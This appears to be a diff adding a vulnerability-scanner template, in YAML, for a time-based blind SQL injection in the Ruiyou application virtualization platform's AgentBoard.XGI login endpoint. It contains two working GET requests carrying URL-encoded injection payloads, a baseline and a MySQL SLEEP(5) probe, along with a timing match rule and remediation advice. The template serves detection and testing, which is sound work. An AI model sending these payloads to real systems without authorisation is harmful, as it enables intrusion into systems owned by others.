@@ -1,0 +1,79 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1278
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /AgentBoard.XGI?user=1%27+AND+%28SELECT+8599+FROM+%28SELECT%280%29%29ybrN%29+AND+%27NjRv%27%3D%27NjRv&cmd=UserLogin
+    Headers: 'Cookie: PHPSESSID=h0r6todohj9kv8etikk8q7qb11; CookieLanguageName=ZH-CN'
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 基线步骤：延时表达式替换为 0，测量响应耗时
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /AgentBoard.XGI?user=1%27+AND+%28SELECT+8599+FROM+%28SELECT%28SLEEP%285%29%29%29ybrN%29+AND+%27NjRv%27%3D%27NjRv&cmd=UserLogin
+    Headers: 'Cookie: PHPSESSID=h0r6todohj9kv8etikk8q7qb11; CookieLanguageName=ZH-CN'
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 注入步骤：拼接延时载荷（仅延时探测，不取数）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 4000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - sqli
+  - rce
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 瑞友天翼应用虚拟化系统AgentBoard.XGISQL注入漏洞
+    Description: |-
+      瑞友天翼应用虚拟化系统是西安瑞友信息技术资讯有限公司研发的具有自主知识产权，基于服务器计算架构的应用虚拟化平台。它将用户各种应用软件集中部署在瑞友天翼服务器(群)上，客户端通过WEB即可快速安全的访问经服务器上授权的应用软件，实现集中应用、远程接入、协同办公等，从而为用户打造集中、便捷、安全、高效的虚拟化支撑平台。瑞友天翼应用虚拟化系统存在SQL注入漏洞，未经身份认证的远程攻击者可以利用该漏洞在目标系统上执行任意代码，（该漏洞是通过SQL注入写入后门文件进行代码执行）
+      基线时间盲注：第 1 步将延时表达式替换为 0 作基线；第 2 步注入 MySQL SLEEP 延时 5 秒；注入趟耗时 ≥ 基线 + 4000ms 即判定。基线同趟实测，只做延时探测不取数。
+      后端不支持该延时函数、接口需鉴权或网络抖动过大时漏报/偶发误判，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: app.name="REALOR 瑞友天翼虚拟化平台"
+  en:
+    Name: Ruiyou SQL Injection (Time-based Blind)
+    Description: |-
+      Baseline time-based blind: step 1 replaces the delay expression with 0 as baseline; step 2 injects MySQL SLEEP delay of 5 s; >= baseline + 4000 ms confirms it. Delay probing only.
+      Misses when the backend lacks the delay function or the endpoint requires authentication; verify after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: Ruiyou
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
